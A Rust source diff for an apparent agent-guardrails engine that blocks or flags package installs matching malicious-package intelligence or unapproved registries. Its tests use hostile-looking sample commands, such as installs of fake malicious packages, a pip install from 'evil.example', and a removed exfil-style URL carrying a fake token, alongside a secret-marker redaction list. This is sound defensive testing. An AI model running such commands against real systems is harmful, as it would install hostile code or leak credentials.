++    fn read(&self, attempt: &ActionAttempt, fwd: &EngineForwardFrame) -> PackageUse {
++        let mut found = PackageUse::default();
++        if !matches!(
++            attempt.action_class,
++            ActionClass::Exec | ActionClass::Elevate
++        ) {
++            return found;
++        }
++        for command in command_texts(attempt, fwd) {
++            let read = self.catalog.package_use(self.roles, command);
++            found.purls.extend(read.purls);
++            found.registries.extend(read.registries);
++        }
++        found
++    }
++}
++
++pub(crate) fn scan_intel_observables<'a>(
+     indexes: impl Iterator<Item = &'a LoadedIntelIndex> + Clone,
+     breaker: &mut IntelCircuitBreaker,
++    packages: &PackageReader,
+     attempt: &ActionAttempt,
+     fwd: &EngineForwardFrame,
+     now_wall: Timestamp,
+-    outcome: &mut DetectionOutcome,
+-) {
+-    for (kind, value) in extract_observables(attempt, fwd) {
++) -> IntelScan {
++    let mut scan = IntelScan::default();
++    let package_use = packages.read(attempt, fwd);
++    if package_use.registries.iter().any(|r| !r.approved) {
++        scan.classes.insert(IntelClass::UnknownRegistry);
++    }
++    for observable in extract_observables(attempt, fwd, &package_use) {
+         for loaded in indexes.clone() {
+             if let Ok(lookup) = loaded.index.lookup_with_tier(
+-                kind,
+-                &value,
++                observable.kind,
++                &observable.value,
+                 &attempt.device_id,
+                 now_wall.as_millisecond(),
+                 loaded.mode,
+                 breaker,
+             ) {
+-                apply_intel_verdict(attempt, &lookup.verdict, &value, now_wall, outcome);
++                if observable.reaches_policy
++                    && let Some(class) = intel_class_of(&lookup.verdict)
++                {
++                    scan.classes.insert(class);
++                }
++                apply_intel_verdict(
++                    attempt,
++                    &lookup.verdict,
++                    &observable.value,
++                    now_wall,
++                    &mut scan.outcome,
++                );
+             }
+         }
+     }
++    scan
++}
++
++/// Block-mode malicious matches are `Malicious`; a suspicious match, or a malicious one the index
++/// capped to Ask, is `Suspicious`. Watch-only matches stay findings.
++fn intel_class_of(verdict: &ReputationVerdict) -> Option<IntelClass> {
++    let (matched, malicious) = match verdict {
++        ReputationVerdict::Malicious(m) => (m, true),
++        ReputationVerdict::Suspicious(m) => (m, false),
++        ReputationVerdict::Vulnerable(_)
++        | ReputationVerdict::Withdrawn
++        | ReputationVerdict::Unrated => {
++            return None;
++        }
++    };
++    match matched.effective_mode {
++        Mode::Block if malicious => Some(IntelClass::Malicious),
++        Mode::Block | Mode::Ask => Some(IntelClass::Suspicious),
++        Mode::Watch | Mode::Off => None,
++    }
+ }
+ 
+ pub(crate) fn derive_target_classes<'a>(
+@@ -173,93 +267,6 @@ pub(crate) fn pick_stricter(a: Option<Verdict>, b: Option<Verdict>) -> Option<Ve
+     }
+ }
+ 
+-pub(crate) fn redact_target_for_finding(target: &str, has_secret: bool) -> String {
+-    if has_secret {
+-        return "[redacted:secret-content]".to_owned();
+-    }
+-    let mut cleaned = String::with_capacity(target.len().min(256));
+-    for word in target.split_whitespace() {
+-        if !cleaned.is_empty() {
+-            cleaned.push(' ');
+-        }
+-        cleaned.push_str(&scrub_target_word(word));
+-        if cleaned.len() >= 256 {
+-            break;
+-        }
+-    }
+-    cleaned.chars().take(256).collect()
+-}
+-
+-fn scrub_target_word(word: &str) -> String {
+-    let lower = word.to_ascii_lowercase();
+-    for marker in [
+-        "sk-",
+-        "ghp_",
+-        "gho_",
+-        "ghs_",
+-        "glpat-",
+-        "akia",
+-        "xoxb-",
+-        "xoxp-",
+-        "bearer ",
+-        "token=",
+-        "password=",
+-        "secret=",
+-        "api_key=",
+-    ] {
+-        if lower.contains(marker) && !lower.contains("://") {
+-            return "[redacted:secret-content]".to_owned();
+-        }
+-    }
+-    if let Some((scheme, rest)) = word.split_once("://").filter(|(s, _)| {
+-        !s.is_empty()
+-            && s.bytes()
+-                .all(|b| b.is_ascii_alphanumeric() || b == b'+' || b == b'-')
+-    }) {
+-        let without_frag = rest.split('#').next().unwrap_or(rest);
+-        let (before_query, had_query) = match without_frag.split_once('?') {
+-            Some((path, _)) => (path, true),
+-            None => (without_frag, false),
+-        };
+-        let (authority, path) = match before_query.split_once('/') {
+-            Some((auth, tail)) => (auth, Some(tail)),
+-            None => (before_query, None),
+-        };
+-        let safe_host = match authority.rsplit_once('@') {
+-            Some((_, host)) => format!("<redacted-userinfo>@{host}"),
+-            None => authority.to_owned(),
+-        };
+-        let mut rebuilt = format!("{scheme}://{safe_host}");
+-        if let Some(p) = path {
+-            rebuilt.push('/');
+-            rebuilt.push_str(p);
+-        }
+-        if had_query {
+-            rebuilt.push_str("?<redacted-query>");
+-        }
+-        return rebuilt;
+-    }
+-    for marker in [
+-        "sk-",
+-        "ghp_",
+-        "gho_",
+-        "ghs_",
+-        "glpat-",
+-        "akia",
+-        "xoxb-",
+-        "xoxp-",
+-        "token=",
+-        "password=",
+-        "secret=",
+-        "api_key=",
+-    ] {
+-        if lower.contains(marker) {
+-            return "[redacted:secret-content]".to_owned();
+-        }
+-    }
+-    word.to_owned()
+-}
+-
+ fn apply_intel_verdict(
+     attempt: &ActionAttempt,
+     verdict: &ReputationVerdict,
+@@ -308,36 +315,77 @@ fn apply_intel_verdict(
+     });
+ }
+ 
++fn command_texts<'a>(attempt: &'a ActionAttempt, fwd: &'a EngineForwardFrame) -> Vec<&'a str> {
++    let mut texts = Vec::with_capacity(2);
++    for raw in [attempt.target.as_str(), fwd.command_line.as_str()] {
++        let trimmed = raw.trim();
++        if !trimmed.is_empty() && !texts.contains(&trimmed) {
++            texts.push(trimmed);
++        }
++    }
++    texts
++}
++
+ fn extract_observables(
+     attempt: &ActionAttempt,
+     fwd: &EngineForwardFrame,
+-) -> Vec<(ObservableKind, String)> {
++    packages: &PackageUse,
++) -> Vec<Observable> {
+     let mut out = Vec::new();
+-    for raw in [&attempt.target, &fwd.command_line] {
+-        let trimmed = raw.trim();
+-        if trimmed.is_empty() {
+-            continue;
+-        }
++    for trimmed in command_texts(attempt, fwd) {
+         for token in trimmed.split_whitespace() {
+-            if token.starts_with("pkg:") {
+-                out.push((ObservableKind::PackagePurl, token.to_owned()));
+-            } else if token.starts_with("https://") || token.starts_with("http://") {
+-                out.push((ObservableKind::Url, token.to_owned()));
++            if token.starts_with("https://") || token.starts_with("http://") {
++                push_observable(&mut out, ObservableKind::Url, token.to_owned(), false);
+                 if let Some(host) = extract_url_host(token) {
+-                    out.push((ObservableKind::Domain, host));
++                    push_observable(&mut out, ObservableKind::Domain, host, false);
+                 }
+             } else if token.starts_with("GHSA-") {
+-                out.push((ObservableKind::Ghsa, token.to_owned()));
++                push_observable(&mut out, ObservableKind::Ghsa, token.to_owned(), false);
+             } else if token.starts_with("CVE-") {
+-                out.push((ObservableKind::Cve, token.to_owned()));
++                push_observable(&mut out, ObservableKind::Cve, token.to_owned(), false);
+             } else if token.len() == 64 && token.bytes().all(|b| b.is_ascii_hexdigit()) {
+-                out.push((ObservableKind::Sha256, token.to_ascii_lowercase()));
++                push_observable(
++                    &mut out,
++                    ObservableKind::Sha256,
++                    token.to_ascii_lowercase(),
++                    false,
++                );
+             }
+         }
+     }
++    for purl in &packages.purls {
++        push_observable(&mut out, ObservableKind::PackagePurl, purl.clone(), true);
++    }
++    for registry in &packages.registries {
++        push_observable(
++            &mut out,
++            ObservableKind::Domain,
++            registry.host.clone(),
++            true,
++        );
++    }
+     out
+ }
+ 
++fn push_observable(
++    out: &mut Vec<Observable>,
++    kind: ObservableKind,
++    value: String,
++    reaches_policy: bool,
++) {
++    match out
++        .iter_mut()
++        .find(|seen| seen.kind == kind && seen.value == value)
++    {
++        Some(seen) => seen.reaches_policy |= reaches_policy,
++        None => out.push(Observable {
++            kind,
++            value,
++            reaches_policy,
++        }),
++    }
++}
++
+ fn extract_url_host(url: &str) -> Option<String> {
+     let without_scheme = url
+         .strip_prefix("https://")
+@@ -357,22 +405,6 @@ fn extract_url_host(url: &str) -> Option<String> {
+ mod tests {
+     use super::*;
+ 
+-    #[test]
+-    fn redacts_url_userinfo_query_tokens_and_secrets_in_findings() {
+-        let with_userinfo =
+-            "https://alice:hunter2@evil.example/exfil?token=ghp_SecretToken12345#frag";
+-        let scrubbed = redact_target_for_finding(with_userinfo, false);
+-        assert!(!scrubbed.contains("hunter2"), "got {scrubbed}");
+-        assert!(!scrubbed.contains("alice"), "got {scrubbed}");
+-        assert!(!scrubbed.contains("ghp_"), "got {scrubbed}");
+-        assert!(
+-            scrubbed.contains("https://<redacted-userinfo>@evil.example/exfil?<redacted-query>")
+-        );
+-
+-        let raw_secret = redact_target_for_finding("sk-proj-supersecretkeyvalue123456", false);
+-        assert_eq!(raw_secret, "[redacted:secret-content]");
+-    }
+-
+     fn make_pack_json(pack_id: &str, observables: &[&str], extra_root_field: &str) -> String {
+         let records_json: Vec<String> = observables
+             .iter()
+@@ -451,7 +483,7 @@ mod tests {
+     }
+ 
+     #[test]
+-    fn evaluate_intel_observables_applies_pack_mode_and_shared_breaker() {
++    fn scan_applies_pack_mode_and_shared_breaker() {
+         let _ = std::any::type_name::<crate::types::IntelPackSource>();
+         let shipped_json = make_pack_json(
+             "grdr.intel.shipped",
+@@ -492,51 +524,154 @@ mod tests {
+         );
+         assert!(report.refused.is_empty());
+ 
++        let packages = PackageReader::load().expect("package table loads");
+         let mut breaker = IntelCircuitBreaker::default();
+         let now = Timestamp::from_millisecond(1_700_000_000_000).expect("ts");
+-        let eval = |target: &str, brk: &mut IntelCircuitBreaker| {
+-            let attempt = make_attempt("dev_1", target);
++        let eval = |package: &str, brk: &mut IntelCircuitBreaker| {
++            let attempt = make_attempt("dev_1", &format!("npm install {package}"));
+             let fwd = EngineForwardFrame {
+                 session_id: "sess_1".to_owned(),
+                 ..EngineForwardFrame::default()
+             };
+-            let mut outcome = DetectionOutcome::default();
+-            evaluate_intel_observables(
++            scan_intel_observables(
+                 shipped.iter().chain(org_loaded.iter()),
+                 brk,
++                &packages,
+                 &attempt,
+                 &fwd,
+                 now,
+-                &mut outcome,
+-            );
+-            outcome
++            )
++            .outcome
+         };
+ 
+-        let out_watch = eval("pkg:npm/org-watch@1.0.5", &mut breaker);
++        let out_watch = eval("org-watch@1.0.5", &mut breaker);
+         assert_eq!(out_watch.escalated_verdict, None);
+         assert_eq!(out_watch.findings.len(), 1);
+ 
+-        let out_ask = eval("pkg:npm/org-ask@1.0.5", &mut breaker);
++        let out_ask = eval("org-ask@1.0.5", &mut breaker);
+         assert_eq!(out_ask.escalated_verdict, Some(Verdict::StepUp));
+ 
+         // Hits 1 & 2 from shipped Block pack -> Deny
+         assert_eq!(
+-            eval("pkg:npm/shipped-1@1.0.5", &mut breaker).escalated_verdict,
++            eval("shipped-1@1.0.5", &mut breaker).escalated_verdict,
+             Some(Verdict::Deny)
+         );
+         assert_eq!(
+-            eval("pkg:npm/shipped-2@1.0.5", &mut breaker).escalated_verdict,
++            eval("shipped-2@1.0.5", &mut breaker).escalated_verdict,
+             Some(Verdict::Deny)
+         );
+         // Hit 3 from org Block pack -> Deny (fills the 3/hour shared cap)
+         assert_eq!(
+-            eval("pkg:npm/org-block-1@1.0.5", &mut breaker).escalated_verdict,
++            eval("org-block-1@1.0.5", &mut breaker).escalated_verdict,
+             Some(Verdict::Deny)
+         );
+         // Hit 4 from org Block pack -> breaker caps Block at StepUp
+         assert_eq!(
+-            eval("pkg:npm/org-block-2@1.0.5", &mut breaker).escalated_verdict,
++            eval("org-block-2@1.0.5", &mut breaker).escalated_verdict,
+             Some(Verdict::StepUp)
+         );
+     }
++
++    fn scan_with(packs: &[(&str, Mode, &[&str])], command: &str) -> IntelScan {
++        let sources: Vec<IntelPackSource> = packs
++            .iter()
++            .map(|(name, mode, purls)| IntelPackSource {
++                name: format!("{name}.json"),
++                pack_json: make_pack_json(name, purls, ""),
++                mode: *mode,
++            })
++            .collect();
++        let mut epoch = 0_u64;
++        let mut digest = String::new();
++        let (loaded, report) = sync_org_intel_indexes(&sources, &mut epoch, &mut digest);
++        assert!(report.refused.is_empty(), "{:?}", report.refused);
++        let fwd = EngineForwardFrame {
++            session_id: "sess_1".to_owned(),
++            command_line: command.to_owned(),
++            ..EngineForwardFrame::default()
++        };
++        scan_intel_observables(
++            loaded.iter(),
++            &mut IntelCircuitBreaker::default(),
++            &PackageReader::load().expect("package table loads"),
++            &make_attempt("dev_1", "Bash"),
++            &fwd,
++            Timestamp::from_millisecond(1_700_000_000_000).expect("ts"),
++        )
++    }
++
++    #[test]
++    fn package_matches_become_policy_classes_by_pack_mode() {
++        let blocked = [("org.block", Mode::Block, &["pkg:npm/evil-pkg"][..])];
++        let asked = [("org.ask", Mode::Ask, &["pkg:npm/evil-pkg"][..])];
++        let watched = [("org.watch", Mode::Watch, &["pkg:npm/evil-pkg"][..])];
++
++        let malicious = scan_with(&blocked, "npm install evil-pkg@1.0.5");
++        assert_eq!(malicious.classes, BTreeSet::from([IntelClass::Malicious]));
++        assert_eq!(malicious.outcome.findings.len(), 1);
++
++        let suspicious = scan_with(&asked, "npm install evil-pkg@1.0.5");
++        assert_eq!(suspicious.classes, BTreeSet::from([IntelClass::Suspicious]));
++
++        let name_only = scan_with(&blocked, "npx -y evil-pkg");
++        assert_eq!(name_only.classes, BTreeSet::from([IntelClass::Suspicious]));
++
++        let watch_only = scan_with(&watched, "npm install evil-pkg@1.0.5");
++        assert!(watch_only.classes.is_empty());
++        assert_eq!(watch_only.outcome.findings.len(), 1);
++
++        let out_of_range = scan_with(&blocked, "npm install evil-pkg@2.5.0");
++        assert!(out_of_range.classes.is_empty());
++        assert!(out_of_range.outcome.findings.is_empty());
++    }
++
++    #[test]
++    fn an_unapproved_registry_is_a_class_and_an_approved_one_is_not() {
++        let scan = scan_with(
++            &[],
++            "pip install --index-url https://evil.example/simple requests",
++        );
++        assert_eq!(scan.classes, BTreeSet::from([IntelClass::UnknownRegistry]));
++        let default_registry = scan_with(
++            &[],
++            "npm install --registry https://registry.npmjs.org/ left-pad",
++        );
++        assert!(default_registry.classes.is_empty());
++    }
++
++    #[test]
++    fn commands_without_coordinates_look_nothing_up() {
++        let reader = PackageReader::load().expect("package table loads");
++        for command in [
++            "ls -la",
++            "git status",
++            "npm install",
++            "cargo build --locked",
++            "cat notes.md",
++        ] {
++            let fwd = EngineForwardFrame {
++                command_line: command.to_owned(),
++                ..EngineForwardFrame::default()
++            };
++            let attempt = make_attempt("dev_1", "Bash");
++            let found = reader.read(&attempt, &fwd);
++            assert!(found.is_empty(), "{command}");
++            assert!(
++                extract_observables(&attempt, &fwd, &found).is_empty(),
++                "{command} must reach no intel index"
++            );
++        }
++    }
++
++    #[test]
++    fn a_package_command_outside_exec_is_not_read() {
++        let reader = PackageReader::load().expect("package table loads");
++        let mut attempt = make_attempt("dev_1", "npm install evil-pkg");
++        attempt.action_class = grdr_model::ActionClass::FileRead;
++        assert!(
++            reader
++                .read(&attempt, &EngineForwardFrame::default())
++                .is_empty()
++        );
++    }
+ }
+diff --git a/programs/grdr-engine/src/main.rs b/programs/grdr-engine/src/main.rs
+index eca22ccba3cdfcb1b267c4b7c39ff9f00440c026..2a3cd9fd6b3fa809bc36b2ca293515633677765c 100644
+--- a/programs/grdr-engine/src/main.rs
++++ b/programs/grdr-engine/src/main.rs
+@@ -10,10 +10,13 @@
+ mod codec;
+ mod detections;
+ mod discovery;
++mod finding_redact;
+ mod infer_client;
+ mod intel_match;
+ mod pipeline;
+ #[cfg(test)]
++mod pipeline_intel_tests;
++#[cfg(test)]
+ mod pipeline_mcp_tests;
+ mod reply_fit;
+ mod step_counters;
+diff --git a/programs/grdr-engine/src/pipeline_eval.rs b/programs/grdr-engine/src/pipeline_eval.rs
+index 495ac7b5817e8eb3606bae9b4a645bf1bcd3f509..42832fbad793d6afb174ee7265d9dd50a8fb5b5c 100644
+--- a/programs/grdr-engine/src/pipeline_eval.rs
++++ b/programs/grdr-engine/src/pipeline_eval.rs
+@@ -96,7 +96,7 @@ impl StatelessEngine {
+             .filter(|id| !id.is_empty())
+             .map(ToOwned::to_owned)
+             .collect();
+-        let opts = RequestBuildOptions {
++        let mut opts = RequestBuildOptions {
+             identity_mode: IdentityMode::Named,
+             host_profile: self.install_profile,
+             actor_kind: if attempt.agent_name.trim().is_empty() {
+@@ -140,6 +140,8 @@ impl StatelessEngine {
+             },
+             ..RequestBuildOptions::default()
+         };
++        let intel = self.detector.scan_intel(&attempt, fwd, now_wall);
++        opts.intel.classes = intel.classes;
+         let state_key = opts.scoped_session_key(&attempt.session_id).into_owned();
+         let mut entropy = CryptoEntropy;
+         let _ = self
+@@ -205,9 +207,13 @@ impl StatelessEngine {
+             });
+         }
+ 
+-        let det = self
+-            .detector
+-            .inspect_attempt(&attempt, fwd, unsigned_receipt.verdict, now_wall);
++        let det = self.detector.inspect_attempt(
++            &attempt,
++            fwd,
++            unsigned_receipt.verdict,
++            now_wall,
++            intel.outcome,
++        );
+         for adv_label in &det.advisory_labels {
+             self.policy.record_advisory_label(&state_key, adv_label);
+         }
+diff --git a/programs/grdr-engine/src/pipeline_intel_tests.rs b/programs/grdr-engine/src/pipeline_intel_tests.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..54d69ac550a369cf02e5d7b957003b8921177a68
+--- /dev/null
++++ b/programs/grdr-engine/src/pipeline_intel_tests.rs
+@@ -0,0 +1,216 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++//! The engine reads the package a command installs or runs, checks it against the intelligence
++//! packs it holds, and the shipped supply-chain pack decides what to do with the result.
++
++use grdr_core::policy::compile_cedar_pack_from_sources;
++use grdr_model::proto_conv::approval_grade_to_proto;
++use grdr_model::{ApprovalGrade, InstallProfile, Mode, PolicyPack};
++use grdr_wire::messages::{
++    BundleLoadFrame, EngineForwardFrame, EngineResultFrame, WireActionClass, WireControlPoint,
++    WireVerdict,
++};
++use jiff::Timestamp;
++
++use crate::pipeline::StatelessEngine;
++use crate::types::IntelPackSource;
++
++const SUPPLY_CHAIN_PACK_TOML: &str = include_str!("../../../packs/supply-chain/pack.toml");
++const SUPPLY_CHAIN_RULES: &str =
++    include_str!("../../../packs/supply-chain/rules/supply-chain.cedar");
++const NPM_PACK: &str =
++    include_str!("../../../crates/grdr-intel/tests/fixtures/sample-intel-pack.json");
++const MALICIOUS_RULE: &str = "supply-chain.intel-malicious";
++const SUSPICIOUS_RULE: &str = "supply-chain.intel-suspicious";
++const REGISTRY_RULE: &str = "supply-chain.unapproved-registry";
++
++fn now() -> Timestamp {
++    Timestamp::from_second(1_760_000_000).expect("timestamp")
++}
++
++fn pypi_pack(purl: &str, version_range: Option<&str>) -> String {
++    let range = version_range.map_or_else(String::new, |r| format!(r#","version_range":"{r}""#));
++    format!(
++        r#"{{"pack_id":"org.intel.pypi","kind":"intel","polarity":"protect","version":"1.0.0","channel":"standard","publisher":"org","guard_domains":[],"records":[{{"id":"GRDRI-2026-90001","title":"malicious mcp server package","severity":"critical","withdrawn":false,"observables":[{{"kind":"package-purl","value":"{purl}"{range}}}],"evidence":[{{"feed":"ossf","organisation":"OpenSSF","method_family":"human_review","nature":"malicious","review_state":"published_external_human_review","disposition":"active","reference_url":null,"summary":"test entry"}}]}}]}}"#
++    )
++}
++
++fn supply_chain_pack() -> PolicyPack {
++    let mut pack = compile_cedar_pack_from_sources(SUPPLY_CHAIN_PACK_TOML, SUPPLY_CHAIN_RULES)
++        .expect("supply-chain pack compiles");
++    for rule in &mut pack.rules {
++        rule.mode = Mode::Block;
++    }
++    pack
++}
++
++fn engine_with_intel(packs: &[&str]) -> StatelessEngine {
++    let mut engine = StatelessEngine::new(
++        "dev-intel".to_owned(),
++        8,
++        100,
++        now(),
++        InstallProfile::Protected,
++        Mode::Block,
++        None,
++    )
++    .expect("engine boots");
++    let sources: Vec<IntelPackSource> = packs
++        .iter()
++        .enumerate()
++        .map(|(i, json)| IntelPackSource {
++            name: format!("pack-{i}.json"),
++            pack_json: (*json).to_owned(),
++            mode: Mode::Block,
++        })
++        .collect();
++    let report = engine.sync_org_intel(&sources);
++    assert!(report.refused.is_empty(), "{:?}", report.refused);
++    engine
++        .apply_bundle(
++            &BundleLoadFrame {
++                epoch: 2,
++                pack_blobs: vec![serde_json::to_vec(&supply_chain_pack()).expect("encode pack")],
++                grant_blobs: Vec::new(),
++                kill_switch_active: false,
++                kill_switch_reason: String::new(),
++                device_max_grade: approval_grade_to_proto(ApprovalGrade::G2),
++            },
++            now(),
++        )
++        .expect("bundle applies");
++    engine
++}
++
++fn run(engine: &mut StatelessEngine, id: &str, command: &str) -> EngineResultFrame {
++    let frame = EngineForwardFrame {
++        request_id: id.into(),
++        attempt_id: id.into(),
++        agent: "claude-code".into(),
++        control_point: WireControlPoint::Hook as i32,
++        action_class: WireActionClass::Exec as i32,
++        session_id: "sess-intel".into(),
++        target: command.into(),
++        summary: "Bash".into(),
++        command_line: command.into(),
++        epoch: engine.epoch,
++        tool_name: "Bash".into(),
++        device_id: "dev-intel".into(),
++        ..EngineForwardFrame::default()
++    };
++    engine.evaluate_forward(&frame, now()).expect("evaluates")
++}
++
++/// A hook cannot hold a decision, so an Ask rule answers Block with a retry token for the approval.
++fn asks(res: &EngineResultFrame, rule: &str) -> bool {
++    res.verdict == WireVerdict::Block as i32 && res.retry_token.is_some() && res.rule_id == rule
++}
++
++fn blocks(res: &EngineResultFrame, rule: &str) -> bool {
++    res.verdict == WireVerdict::Block as i32 && res.retry_token.is_none() && res.rule_id == rule
++}
++
++#[test]
++fn every_install_form_of_a_malicious_package_is_denied_by_the_supply_chain_rule() {
++    let mut engine = engine_with_intel(&[NPM_PACK]);
++    for (i, command) in [
++        "npm install guardrails-fake-helper@1.0.5",
++        "pnpm add guardrails-fake-helper@1.0.5",
++        "yarn add guardrails-fake-helper@1.0.5",
++        "npx -y guardrails-fake-helper@1.0.5",
++        "sudo npm i -g guardrails-fake-helper@1.0.5",
++        "cd app && npm install guardrails-fake-helper@1.0.5",
++    ]
++    .into_iter()
++    .enumerate()
++    {
++        let res = run(&mut engine, &format!("m{i}"), command);
++        assert!(blocks(&res, MALICIOUS_RULE), "`{command}`: {res:?}");
++    }
++}
++
++#[test]
++fn a_malicious_mcp_server_package_is_caught_when_launched_with_npx_or_uvx() {
++    let pypi = pypi_pack("pkg:pypi/evil-mcp", None);
++    let mut engine = engine_with_intel(&[NPM_PACK, pypi.as_str()]);
++    let listed = run(&mut engine, "uvx-listed", "uvx evil-mcp@1.0.0");
++    assert!(asks(&listed, SUSPICIOUS_RULE), "{listed:?}");
++    let unversioned = run(
++        &mut engine,
++        "npx-unversioned",
++        "npx -y guardrails-fake-helper",
++    );
++    assert!(asks(&unversioned, SUSPICIOUS_RULE), "{unversioned:?}");
++}
++
++#[test]
++fn a_package_in_a_malicious_version_range_is_denied_over_uvx() {
++    let pypi = pypi_pack("pkg:pypi/evil-mcp", Some(">=1.0.0, <2.0.0"));
++    let mut engine = engine_with_intel(&[pypi.as_str()]);
++    let hit = run(&mut engine, "uvx-ranged", "uvx evil-mcp@1.4.0");
++    assert!(blocks(&hit, MALICIOUS_RULE), "{hit:?}");
++    let fixed = run(&mut engine, "uvx-fixed", "uvx evil-mcp@2.0.0");
++    assert_eq!(fixed.verdict, WireVerdict::Allow as i32, "{fixed:?}");
++}
++
++#[test]
++fn an_install_from_an_unapproved_registry_asks() {
++    let mut engine = engine_with_intel(&[NPM_PACK]);
++    let unapproved = run(
++        &mut engine,
++        "registry",
++        "pip install --index-url https://evil.example/simple requests",
++    );
++    assert!(asks(&unapproved, REGISTRY_RULE), "{unapproved:?}");
++    let approved = run(
++        &mut engine,
++        "approved-registry",
++        "pip install --index-url https://pypi.org/simple requests",
++    );
++    assert_eq!(approved.verdict, WireVerdict::Allow as i32, "{approved:?}");
++}
++
++#[test]
++fn clean_and_unrelated_commands_are_allowed() {
++    let mut engine = engine_with_intel(&[NPM_PACK]);
++    for (i, command) in [
++        "npm install left-pad@1.3.0",
++        "npm install",
++        "pip install requests",
++        "cargo build --locked",
++        "ls -la",
++    ]
++    .into_iter()
++    .enumerate()
++    {
++        let res = run(&mut engine, &format!("c{i}"), command);
++        assert_eq!(
++            res.verdict,
++            WireVerdict::Allow as i32,
++            "`{command}`: {res:?}"
++        );
++    }
++}
++
++#[test]
++fn a_dry_run_reports_the_same_verdict_without_recording_anything() {
++    let mut engine = engine_with_intel(&[NPM_PACK]);
++    let mut probe = EngineForwardFrame {
++        request_id: "dry".into(),
++        attempt_id: "dry".into(),
++        agent: "claude-code".into(),
++        control_point: WireControlPoint::Hook as i32,
++        action_class: WireActionClass::Exec as i32,
++        session_id: "sess-intel".into(),
++        target: "npm install guardrails-fake-helper@1.0.5".into(),
++        epoch: engine.epoch,
++        device_id: "dev-intel".into(),
++        dry_run: true,
++        ..EngineForwardFrame::default()
++    };
++    probe.command_line.clone_from(&probe.target);
++    let res = engine.evaluate_forward(&probe, now()).expect("dry run");
++    assert!(blocks(&res, MALICIOUS_RULE), "{res:?}");
++    assert!(res.authored_records.is_empty());
++}
